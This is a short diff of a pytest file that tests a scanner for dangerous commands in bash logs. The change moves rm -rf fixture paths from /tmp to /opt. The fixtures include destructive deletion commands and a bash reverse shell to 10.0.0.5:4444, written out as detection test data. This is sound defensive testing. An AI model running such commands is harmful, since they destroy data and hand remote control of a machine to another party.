@@ -219,7 +219,7 @@ class TestTakeoverCommands:
         }
         assert "dangerous_command" not in {w["signal"] for w in data["warnings"]}
 
-    @pytest.mark.parametrize("commands", [["rm -rf /tmp/x"], ["sudo rm -rf /tmp"]])
+    @pytest.mark.parametrize("commands", [["rm -rf /opt/x"], ["sudo rm -rf /tmp"]])
     def test_destructive_alone_is_at_risk(self, tmp_path, commands):
         code, data = _scan(_bash_log(tmp_path / "s.jsonl", commands))
         assert code == 1, data
@@ -233,7 +233,7 @@ class TestTakeoverCommands:
         """Both are reported: the first destructive command in the window must
         not mask a takeover command after it."""
         code, data = _scan(_bash_log(tmp_path / "s.jsonl", [
-            "rm -rf /tmp/build", "ls", "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
+            "rm -rf /opt/build", "ls", "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1",
         ]))
         assert code == 2, data
         signals = {w["signal"] for w in data["warnings"]}
